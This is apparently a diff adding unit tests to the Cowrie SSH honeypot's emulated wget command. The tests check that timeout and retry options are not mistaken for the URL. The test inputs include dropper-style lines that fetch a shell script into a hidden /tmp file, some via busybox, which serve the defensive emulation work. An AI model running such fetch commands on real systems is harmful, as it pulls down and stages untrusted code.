@@ -20,7 +20,7 @@ from twisted.python.failure import Failure
 from twisted.web.client import URI
 from twisted.web.http_headers import Headers
 
-from cowrie.commands.wget import Command_wget
+from cowrie.commands.wget import Command_wget, wget_rate_limiter
 from cowrie.core.artifact import Artifact
 from cowrie.core.config import CowrieConfig
 from cowrie.shell.command import HoneyPotCommand
@@ -399,3 +399,87 @@ class WgetStdoutOutputTests(unittest.TestCase):
     def test_substitution_captures_dash_outfile_body(self) -> None:
         self._serve(b"echo got:$(wget -qO- http://8.8.8.8/page)\n")
         self.assertEqual(self.tr.value(), b"got:fetched-body-bytes\n" + self.PROMPT)
+
+
+class WgetOptionValueTests(unittest.TestCase):
+    """-T and -t take a value; the word after them is not the URL."""
+
+    PROMPT = b"root@unitTest:~# "
+    BODY = b"fetched-body-bytes\n"
+
+    def setUp(self) -> None:
+        self.proto = HoneyPotInteractiveProtocol(FakeAvatar(FakeServer()))
+        self.tr = FakeTransport("", "31337")
+        self.proto.makeConnection(self.tr)
+        self.tr.clear()
+
+        self.tmpdir = tempfile.mkdtemp()
+        self._orig_artifact_dir = Artifact.artifactDir
+        Artifact.artifactDir = self.tmpdir
+
+    def tearDown(self) -> None:
+        Artifact.artifactDir = self._orig_artifact_dir
+        self.proto.connectionLost()
+        for name in os.listdir(self.tmpdir):
+            os.remove(os.path.join(self.tmpdir, name))
+        os.rmdir(self.tmpdir)
+
+    def _fetched(self, line: bytes) -> list[str]:
+        """Run a wget line with treq stubbed; return the URLs it asked for."""
+        urls: list[str] = []
+        headers = Headers({b"content-type": [b"text/html"]})
+        response = mock.Mock(length=len(self.BODY), code=200, phrase=b"OK")
+        response.headers = headers
+
+        def fake_get(url: str, agent: Any = None, **kwargs: Any) -> Any:
+            urls.append(url)
+            return defer.succeed(response)
+
+        def fake_collect(resp: Any, collector: Any) -> Any:
+            collector(self.BODY)
+            return defer.succeed(None)
+
+        with (
+            mock.patch("cowrie.core.download.treq.get", fake_get),
+            mock.patch("cowrie.commands.wget.collect_body", fake_collect),
+            mock.patch.object(wget_rate_limiter, "check", return_value=True),
+        ):
+            self.proto.lineReceived(line)
+        return urls
+
+    def test_timeout_value_is_not_the_url(self) -> None:
+        urls = self._fetched(b"wget -q -T 20 -O /tmp/.wi http://8.8.8.8/bin/wi.sh\n")
+        self.assertEqual(urls, ["http://8.8.8.8/bin/wi.sh"])
+        self.assertEqual(self.tr.value(), self.PROMPT)
+        self.assertTrue(self.proto.fs.exists("/tmp/.wi"))
+
+    def test_busybox_wget_takes_the_same_line(self) -> None:
+        urls = self._fetched(
+            b"busybox wget -q -T 20 -O /tmp/.wi http://8.8.8.8/bin/wi.sh\n"
+        )
+        self.assertEqual(urls, ["http://8.8.8.8/bin/wi.sh"])
+
+    def test_tries_value_is_not_the_url(self) -> None:
+        urls = self._fetched(b"wget -q -t 1 -T 20 -O- http://8.8.8.8/page\n")
+        self.assertEqual(urls, ["http://8.8.8.8/page"])
+        self.assertEqual(self.tr.value(), self.BODY + self.PROMPT)
+
+    def test_long_forms_take_a_value(self) -> None:
+        urls = self._fetched(b"wget -q --timeout=20 --tries=3 -O- http://8.8.8.8/p\n")
+        self.assertEqual(urls, ["http://8.8.8.8/p"])
+
+    def test_no_check_certificate_is_accepted(self) -> None:
+        urls = self._fetched(b"wget -q --no-check-certificate -O- http://8.8.8.8/p\n")
+        self.assertEqual(urls, ["http://8.8.8.8/p"])
+        self.assertEqual(self.tr.value(), self.BODY + self.PROMPT)
+
+    def test_timeout_without_a_value(self) -> None:
+        urls = self._fetched(b"wget -T\n")
+        self.assertEqual(urls, [])
+        self.assertTrue(
+            self.tr.value().startswith(
+                b"wget: option requires an argument -- 'T'\n"
+                b"Usage: wget [OPTION]... [URL]...\n"
+            ),
+            self.tr.value(),
+        )
